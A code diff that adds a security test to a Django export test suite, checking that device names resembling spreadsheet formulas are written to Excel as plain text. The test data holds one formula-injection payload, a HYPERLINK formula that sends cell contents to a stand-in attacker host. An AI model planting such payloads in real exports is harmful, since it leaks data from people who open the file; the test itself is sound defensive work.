@@ -93,6 +93,25 @@ class ClientLayoutExportTests(APITestCase):
         self.assertEqual(again.data["created"], {**imported.data["created"], "New shared list entries": 0})
         self.assertEqual(self.snapshot(3), self.snapshot(2))
 
+    def test_text_that_looks_like_a_formula_is_exported_as_text(self):
+        """Security test: a device named =HYPERLINK(...) must not become a live formula in Excel."""
+        imported = self.upload(CLIENT_SAMPLE.read_bytes(), 2)
+        self.assertEqual(imported.status_code, 201, imported.data)
+        device = PhysicalDevice.objects.active().filter(department_id=2).first()
+        device.name = '=HYPERLINK("http://attacker.example/?leak="&A1,"Open")'
+        device.description = "=1+1"
+        device.save()
+        workbook = load_workbook(BytesIO(self.export(2).content))
+        cells = [cell for sheet in workbook.worksheets for row in sheet.iter_rows() for cell in row
+                 if isinstance(cell.value, str) and cell.value.startswith("=")]
+        self.assertTrue(cells)
+        self.assertEqual({cell.data_type for cell in cells}, {"s"})
+        workbook.close()
+        # The plain-text cells still import again unchanged.
+        again = self.upload(relabel(self.export(2).content, "South"), 3)
+        self.assertEqual(again.status_code, 201, again.data)
+        self.assertTrue(PhysicalDevice.objects.active().filter(department_id=3, name=device.name).exists())
+
     def test_export_requires_read_access(self):
         self.client.force_authenticate(self.viewer)
         self.assertEqual(self.export(3).status_code, 403)
